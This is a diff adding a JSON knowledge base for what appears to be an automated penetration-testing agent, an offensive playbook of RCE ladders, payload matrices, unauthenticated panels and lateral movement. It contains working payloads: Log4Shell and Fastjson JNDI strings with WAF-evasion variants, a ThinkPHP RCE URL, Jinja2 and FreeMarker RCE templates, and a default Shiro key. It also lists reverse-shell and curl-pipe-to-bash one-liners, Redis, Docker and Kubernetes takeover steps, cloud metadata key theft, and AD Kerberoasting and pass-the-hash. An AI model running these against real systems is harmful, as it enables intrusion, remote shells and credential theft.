@@ -1,0 +1,503 @@
+{
+  "source": "kb",
+  "title": "Cerberos doctrine knowledge base (RCE ladders, payload matrices, unauth panels, lateral movement)",
+  "license": "AGPL-3.0-or-later",
+  "license_url": "https://www.gnu.org/licenses/agpl-3.0.txt",
+  "source_url": "Cerberos apps/worker/kb/entries",
+  "copyright": "Copyright (C) 2025 Keygraph, Inc.",
+  "retrieved_at": "2026-12-18",
+  "entries": [
+    {
+      "id": "kb010",
+      "name": "Log4Shell / Log4j RCE (CVE-2021-44228)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "log4j",
+        "log4shell",
+        "cve-2021-44228",
+        "cve-2021-45046",
+        "java"
+      ],
+      "description": "JNDI lookup in Log4j < 2.15.0 evaluates `${jndi:ldap://...}` in ANY logged string.\n\nDetection: send `${jndi:ldap://${env:HOSTNAME}.oob.example/a}` (OOB canary) in User-Agent, header, form field; watch the OOB channel.\nExploit: host a malicious LDAP/HTTP server reachable from the target; `${jndi:ldap://attacker/Exploit}` loads a class.\nBlind confirm: `${${lower:j}ndi:${lower:l}${lower:d}a${lower:p}://...}` bypasses naive WAF blocking \"jndi\".\nVersion window: log4j-core 2.0-beta9 .. 2.14.1 fully vulnerable; 2.15.0 partial (CVE-2021-45046); fixed 2.17.0+.",
+      "references": [
+        "https://logging.apache.org/log4j/2.x/security.html"
+      ],
+      "url": "https://logging.apache.org/log4j/2.x/security.html"
+    },
+    {
+      "id": "kb011",
+      "name": "Spring4Shell / Spring Framework RCE (CVE-2022-22965)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "spring",
+        "spring4shell",
+        "cve-2022-22965",
+        "java",
+        "tomcat"
+      ],
+      "description": "ClassLoader property binding on Spring MVC < 5.2.20 / < 5.3.18 when deployed as WAR on Tomcat.\n\nExploit: POST `class.module.classLoader.[...]` parameters to bind the AccessLogValve, then request the written JSP.\nDetect first: look for `x-www-form-urlencoded` + Java stack traces revealing Spring/Tomcat.\nVersion window: Spring 5.3.0–5.3.17, 5.2.0–5.2.19; JDK9+ required.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb012",
+      "name": "Apache Shiro rememberMe deserialization (CVE-2016-4437 / Shiro-550)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "shiro",
+        "cve-2016-4437",
+        "shiro-550",
+        "rememberme",
+        "java"
+      ],
+      "description": "Shiro < 1.2.5 decrypts the rememberMe cookie with a DEFAULT key (`kPH+bIxk5D2deZiIxcaaaA==`).\n\nExploit: serialize a CommonsBeanutils/URLDNS gadget, AES-CBC encrypt with the default key, base64 -> rememberMe cookie.\nDetection: send a rememberMe cookie encrypted with the default key containing a URLDNS gadget; watch DNS.\nKey rotation exists in >= 1.2.5; blank/known keys still appear in the wild.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb013",
+      "name": "Fastjson autotype RCE",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "fastjson",
+        "java",
+        "autotype",
+        "jndi"
+      ],
+      "description": "Fastjson <= 1.2.47 (and later bypasses) instantiates arbitrary `@type` classes from parsed JSON.\n\nExploit: `{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker/Exploit\",\"autoCommit\":true}`.\nDetect: JSON endpoint that reflects parsed values back; try `{\"@type\":\"java.net.Inet4Address\",\"val\":\"oob.example\"}` canary.\nVersion windows: <= 1.2.47 autotype bypass (no enable needed); 1.2.48+ requires autotype enabled.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb014",
+      "name": "Oracle WebLogic RCE ladder",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "weblogic",
+        "cve-2023-21839",
+        "cve-2020-2883",
+        "wls",
+        "java"
+      ],
+      "description": "High-value WebLogic surfaces, in order of reliability:\n1. CVE-2023-21839 (t3/IIOP JNDI injection) — t3 protocol, `${jndi:ldap://oob/a}` in serialized object.\n2. CVE-2020-2883 (IIOP/T3 deserialization) — Coherence gadget chain.\n3. `/console` + weak creds (weblogic/weblogic01).\n4. UDDI explorer SSRF -> internal admin panels.\nDetection: port 7001/7002 t3 protocol banner; `/wls-wsat/*` endpoints.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb015",
+      "name": "Confluence OGNL injection (CVE-2022-26134 and friends)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "confluence",
+        "cve-2022-26134",
+        "cve-2021-26084",
+        "ognl",
+        "atlassian"
+      ],
+      "description": "Confluence OGNL injection family — inject OGNL into URI path.\n\nCVE-2022-26134: `/${(%40java%2elang%40Runtime...}%40toString}/x` style path; version window 1.0.0–7.4.17, 7.13.0–7.13.7, 7.14.0–7.14.3.\nCVE-2021-26084: OGNL in `queryString` param on pages.action; window < 7.4.11 etc.\nDetection: HTTP 500 with OGNL stack trace confirms evaluation.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb016",
+      "name": "ThinkPHP RCE (5.x debug mode + invokeFunction)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "thinkphp",
+        "php",
+        "invokefunction",
+        "rce"
+      ],
+      "description": "ThinkPHP 5.0.x/5.1.x RCE without auth:\n`/index.php?s=index/think\\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id`\n\nDetect: response containing command output; also `X-Powered-By` / cookie `think_var` hints ThinkPHP.\nVersion window: 5.0.0–5.0.23, 5.1.0–5.1.31.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb020",
+      "name": "PHP-CGI argument injection (CVE-2012-1823)",
+      "category": [
+        "rce-ladder"
+      ],
+      "tags": [
+        "php",
+        "cgi",
+        "cve-2012-1823"
+      ],
+      "description": "PHP running as CGI exposes query strings as PHP options: `?-d allow_url_include=1 -d auto_prepend_file=php://input` + POST body = PHP code.\n\nDetect: any `.php` URL responding to `?-s` (source disclosure).\nStill common on embedded devices and old shared hosting.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb021",
+      "name": "PHP filter chain / LFI-to-RCE",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "php",
+        "lfi",
+        "filter",
+        "rce",
+        "file-disclosure"
+      ],
+      "description": "Convert LFI to RCE on PHP < 8.1 (iconv):\n1. `php://filter/convert.base64-encode/resource=` for source disclosure (find secrets + more LFI targets).\n2. `php://filter/chain...` (php_filter_chain generator) writes arbitrary content into temp file for inclusion.\n3. Log poisoning: include `/var/log/apache2/access.log` after poisoning the User-Agent.\n4. Session poisoning: include `/var/lib/php/sessions/sess_<cookie>` after injecting PHP into a session-stored field.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb030",
+      "name": "AD lateral movement quick ladder",
+      "category": [
+        "lateral"
+      ],
+      "tags": [
+        "active-directory",
+        "windows",
+        "kerberos",
+        "smb",
+        "lateral"
+      ],
+      "description": "With any AD foothold, in order:\n1. `nltest /dclist`, `whoami /groups` — orient.\n2. Kerberoast: `GetUserSPNs.py -request` — crack TGS offline (service account = often admin).\n3. AS-REP roast: accounts with \"Do not require preauth\".\n4. Unconstrained delegation: dump TGTs from memory, replay DC hash.\n5. Pass-the-hash on SMB (impacket psexec/atexec) when NTLM hash captured.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb031",
+      "name": "Cloud metadata to keys",
+      "category": [
+        "lateral"
+      ],
+      "tags": [
+        "ssrf",
+        "cloud",
+        "metadata",
+        "aws",
+        "gcp",
+        "azure",
+        "imds"
+      ],
+      "description": "SSRF becomes cloud key theft:\n- AWS IMDSv1: `http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>` (no header needed).\n- AWS IMDSv2: needs token hop `PUT /latest/api/token` first.\n- GCP: `http://metadata.google.internal/computeMetadata/v1/` with header `Metadata-Flavor: Google`.\n- Azure: `http://169.254.169.254/metadata/instance?api-version=2021-02-01` with header `Metadata: true`.\nCheck EKS/GKE/AKS role permissions before pivoting (list buckets, secrets managers).",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb032",
+      "name": "K8s takeover ladder",
+      "category": [
+        "lateral"
+      ],
+      "tags": [
+        "kubernetes",
+        "k8s",
+        "container",
+        "etcd",
+        "kubelet"
+      ],
+      "description": "From inside or adjacent to a cluster:\n1. Anonymous kubelet: `curl https://<node>:10250/pods` — exec into any container.\n2. Exposed etcd (2379): read secrets directly (client certs often absent).\n3. Service account token in pod (`/var/run/secrets/kubernetes.io/serviceaccount/token`) -> API server as that SA.\n4. Privileged pod -> host mount `/` -> chroot -> node shell.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb040",
+      "name": "JWT attack matrix",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "jwt",
+        "auth",
+        "none-algorithm",
+        "key-confusion"
+      ],
+      "description": "JWT quick ladder:\n1. `alg: none` — strip signature, send header `{\"alg\":\"none\"}`.\n2. Weak HMAC secret — crack offline (hashcat mode 16500), try `secret`, app name, company name.\n3. RS256 -> HS256 key confusion — sign with the public key as HMAC secret.\n4. `kid` injection — path traversal (`../../dev/null`) or SQLi in kid lookup.\n5. exp/nbf missing — token never expires.\nVerify each with a fresh request as an unprivileged user.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb041",
+      "name": "SSTI quick matrix (Jinja2 first)",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "ssti",
+        "jinja",
+        "twig",
+        "freemarker",
+        "template"
+      ],
+      "description": "Detect: `{{7*7}}` -> 49 (Jinja2/Twig), `${7*7}` -> 49 (FreeMarker/Thymeleaf/EL), `<%= 7*7 %>` (ERB).\n\nJinja2 RCE: `{{ cycler.__init__.__globals__.os.popen(\"id\").read() }}` (bypasses `.lower`-class blocklists) or `{{ get_flashed_messages.__globals__[\"__builtins__\"][\"__import__\"](\"os\").popen(\"id\").read() }}`.\nFreeMarker RCE: `<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}`.\nAlways pair with an OOB canary to distinguish evaluation from reflection.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb042",
+      "name": "GraphQL introspection & batching abuse",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "graphql",
+        "api",
+        "introspection",
+        "bola"
+      ],
+      "description": "On any `/graphql` endpoint:\n1. Introspection query -> full schema (map hidden mutations).\n2. Batched queries in one POST (array of queries) -> rate-limit bypass + BOLA sweeps.\n3. Alias overloading for brute-force in a single request.\n4. Mutations found via introspection often skip authz on older stacks.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb043",
+      "name": "Reverse shell one-liners (egress-locked)",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "shell",
+        "reverse",
+        "payload",
+        "rce"
+      ],
+      "description": "Prefer staged over inline when egress is uncertain:\n- bash: `bash -i >& /dev/tcp/HOST/PORT 0>&1`\n- php: `php -r \"exec(\\\"bash -i >& /dev/tcp/HOST/PORT 0>&1\\\");\"` (or `system`/`passthru` depending on disabled functions)\n- node: `require(\"child_process\").exec(\"bash -i >& /dev/tcp/HOST/PORT 0>&1\")`\n- curl staged: `curl http://HOST/x.sh | bash` (works when only HTTP(S) egress).\nDNS-only fallback: `dnsShell` style byte-per-query exfil.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb050",
+      "name": "Unauth admin Panel Directory (top hits)",
+      "category": [
+        "unauth-panel"
+      ],
+      "tags": [
+        "admin",
+        "panel",
+        "unauth",
+        "dashboard"
+      ],
+      "description": "High-yield unauth panels, probe in order:\n/nagios (Nagios XI), /manager/html (Tomcat, check for creds), /phpmyadmin, /adminer.php, /solr (Solr admin), /actuator (Spring Boot — env + heapdump), /druid (Alibaba Druid monitor), /jenkins, /kibana, /grafana (default admin/admin), /zabbix, /nacos (default nacos/nacos), /console (Confluence).",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb051",
+      "name": "Spring Boot Actuator abuse",
+      "category": [
+        "unauth-panel"
+      ],
+      "tags": [
+        "actuator",
+        "spring",
+        "heapdump",
+        "env"
+      ],
+      "description": "Exposed `/actuator/*` on Spring Boot:\n1. `/actuator/env` — secrets in config (DB passwords, cloud keys).\n2. `/actuator/heapdump` — download, `strings`/JXray for in-memory credentials.\n3. `/actuator/refresh` (POST) — re-bind config (Spring Cloud).\n4. `/actuator/gateway/routes` — hidden routes via Spring Cloud Gateway.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb052",
+      "name": "Redis unauth RCE",
+      "category": [
+        "unauth-panel"
+      ],
+      "tags": [
+        "redis",
+        "6379",
+        "rce"
+      ],
+      "description": "Unauth Redis (6379):\n1. `CONFIG SET dir /var/spool/cron` + `SET` crontab line -> root RCE on cron hosts.\n2. `CONFIG SET dir .ssh` + authorized_keys write.\n3. Redis module load (`MODULE LOAD /tmp/exp.so`) on >= 4.0.\n4. Master-slave replication RCE (redis-rogue-server) for 4.x/5.x.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb053",
+      "name": "Docker API unauth takeover",
+      "category": [
+        "unauth-panel"
+      ],
+      "tags": [
+        "docker",
+        "2375",
+        "containerd"
+      ],
+      "description": "Docker daemon on 2375/2376 without TLS:\n1. `curl http://host:2375/containers/json` — enumerate.\n2. Create privileged container mounting host `/:` -> full host takeover.\n3. Alternatively mount `/etc` and inject a root SSH key.\nDetection: `/_ping` returns OK.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb060",
+      "name": "Access control matrix method",
+      "category": [
+        "tech"
+      ],
+      "tags": [
+        "authz",
+        "access-control",
+        "idor",
+        "bola"
+      ],
+      "description": "Systematic authz probing:\n1. Enumerate roles (anonymous / user / admin) via registration or UI hints.\n2. Capture each role’s request set (login as each).\n3. Replay user-role requests with admin session AND admin requests with user session — diff responses.\n4. ID matrix: swap numeric/GUID ids in every GET/PUT/DELETE.\nA single 200-with-other-owners-data beats hours of injection probing.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb061",
+      "name": "SSTI vs XSS disambiguation",
+      "category": [
+        "tech"
+      ],
+      "tags": [
+        "ssti",
+        "xss",
+        "reflected"
+      ],
+      "description": "When input reflects back: `{{7*7}}` -> 49 means SSTI (server template), `<i>x</i>` surviving means XSS at minimum.\nEscaped `{{7*7}}` output means template literal string — try other syntaxes (`${7*7}`, `#{7*7}`, `<%= 7*7 %>`).",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb062",
+      "name": "HTTP request smuggling detection",
+      "category": [
+        "tech"
+      ],
+      "tags": [
+        "smuggling",
+        "cl.te",
+        "te.cl",
+        "request"
+      ],
+      "description": "Differential timing with CL.TE / TE.CL probes. Detect with two backend round-trips:\n1. CL.TE probe: front-end uses Content-Length, backend chunked — a smuggled prefix poisons the next request.\n2. Confirm with a follow-up normal request showing the poisoned prefix or delayed response.\nHigh-value behind CDNs (Cloudflare -> origin) and old HAProxy/Envoy versions.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb070",
+      "name": "Linux privesc quick ladder",
+      "category": [
+        "privesc"
+      ],
+      "tags": [
+        "linux",
+        "sudo",
+        "suid",
+        "privesc",
+        "kernel"
+      ],
+      "description": "Ordered checks on a Linux foothold:\n1. `sudo -l` — GTFOBins any allowed binary.\n2. SUID: `find / -perm -4000 -type f 2>/dev/null` — GTFOBins again.\n3. Writable /etc/passwd or /etc/shadow.\n4. Cron: `grep -r . /etc/cron*` + writable target scripts.\n5. Kernel old? Dirty Pipe (5.8–5.16.11), Dirty Cow (<= 4.8.3).\n6. Capabilities: `getcap -r / 2>/dev/null` (cap_setuid wins).",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb071",
+      "name": "Windows privesc quick ladder",
+      "category": [
+        "privesc"
+      ],
+      "tags": [
+        "windows",
+        "privesc",
+        "service",
+        "alwaysinstallelevated"
+      ],
+      "description": "Ordered checks on a Windows foothold:\n1. `systeminfo` + missing patch correlation (Watson).\n2. Unquoted service paths + writable service binPath.\n3. AlwaysInstallElevated registry keys (both must be 1).\n4. SeImpersonate -> potato family (GodPotato/JuicyPotato).\n5. Stored creds: `cmdkey /list` then runas / DPAPI blobs.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb080",
+      "name": "SQL injection → RCE pivot",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "sqli",
+        "mysql",
+        "postgres",
+        "mssql",
+        "rce"
+      ],
+      "description": "After SQLi confirm:\n- MySQL: `SELECT ... INTO OUTFILE` needs FILE priv + writable webroot; else extract creds and reuse.\n- Postgres: `COPY ... TO PROGRAM` as superuser = direct RCE; `pg_read_file` for secrets.\n- MSSQL: `xp_cmdshell` (re-enable via sp_configure), or UNC-path injection + Responder hash capture.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb081",
+      "name": "NoSQL injection matrix",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "nosql",
+        "mongodb",
+        "mongo",
+        "auth-bypass"
+      ],
+      "description": "MongoDB login bypass: POST `{\"user\":\"admin\",\"pass\":{\"$ne\":\"\"}}` or `{\"$gt\":\"\"}`.\nDetect driver: error strings; `$where` allows JS (older Mongo) -> time-based confirm `{\"$where\":\"sleep(2000)\"}`.\nCouch/Redis variants: key-name injection in older stacks.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb082",
+      "name": "File upload bypass matrix",
+      "category": [
+        "payload"
+      ],
+      "tags": [
+        "upload",
+        "file",
+        "shell",
+        "extension"
+      ],
+      "description": "Ordered bypasses for extension/content checks:\n1. Double extension (`.php.jpg`), trailing dot/space (`.php.`, `.php `) on Windows.\n2. Content-Type retest + magic-byte prefix (GIF89a) for image sniffers.\n3. `.phtml`, `.php5`, `.phar` when `.php` blocked.\n4. Null byte (legacy PHP < 5.3.4) `.php%00.jpg`.\n5. Upload path control (`../` in filename) to land in webroot.\nConfirm with an OOB-fetching script (not just \"uploaded\").",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb090",
+      "name": "OOB canary discipline",
+      "category": [
+        "tech"
+      ],
+      "tags": [
+        "oob",
+        "canary",
+        "interactsh",
+        "blind"
+      ],
+      "description": "For any blind injection (SSRF, XXE, SSTI blind, deserialization blind):\n1. Use the scan's interactsh base host (see facts store OOB entry) with a unique subdomain per probe.\n2. Encode probe context in the subdomain: `inj-<vuln>-<param>-<n>.<base>`.\n3. One hit = confirmed; then escalate to data exfil (DNS or HTTP) only when needed — keep canary traffic minimal.",
+      "references": [],
+      "url": ""
+    },
+    {
+      "id": "kb100",
+      "name": "Cloudflare origin discovery",
+      "category": [
+        "tech"
+      ],
+      "tags": [
+        "cloudflare",
+        "cdn",
+        "origin",
+        "ip"
+      ],
+      "description": "Finding the origin behind Cloudflare:\n1. Historical DNS (SecurityTrails/CT logs for subdomains that were never proxied).\n2. Subdomain sweep — mail/ftp/dev records often unproxied.\n3. Cert transparency: certificates for other vhosts on the same IP.\n4. Origin headers: `X-Forwarded-For` handling, `CF-Connecting-IP` echoes, SSRF as DNS oracle.\nOnly attack the origin with permission (WAF bypass out of scope unless authorized).",
+      "references": [],
+      "url": ""
+    }
+  ]
+}
